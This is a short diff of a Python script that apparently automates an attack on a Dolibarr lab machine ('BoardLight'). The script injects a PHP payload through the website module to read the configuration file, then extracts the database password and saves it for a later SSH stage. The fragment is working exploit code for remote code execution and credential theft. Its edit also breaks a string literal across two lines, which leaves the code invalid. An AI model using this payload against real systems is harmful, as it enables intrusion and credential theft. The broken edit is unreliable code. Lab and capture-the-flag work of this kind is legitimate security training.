@@ -158,12 +158,13 @@ post("website/index.php", {
     "PAGE_CONTENT": '<?PHP echo file_get_contents("/var/www/html/conf/conf.php"); ?>',
 })
 config_page = get(f"public/website/index.php?website={ref}&pageid={page_id}")
-match = re.search(r"dolibarr_main_db_pass\\s*=\\s*'([^']+)'", config_page)
+match = re.search(r"dolibarr_main_db_pass\s*=\s*'([^']+)'", config_page)
 assert match, "Web foothold could not recover the real Dolibarr database password"
 password = match.group(1)
 output = os.environ.get("BOARDLIGHT_CREDENTIAL_OUTPUT", "/tmp/boardlight-ssh-password")
 with open(output, "w", encoding="utf-8") as handle:
-    handle.write(password + "\\n")
+    handle.write(password + "
+")
 os.chmod(output, 0o600)
 print("PASS: Same native Web RCE disclosed the real application credential for the SSH stage")
 
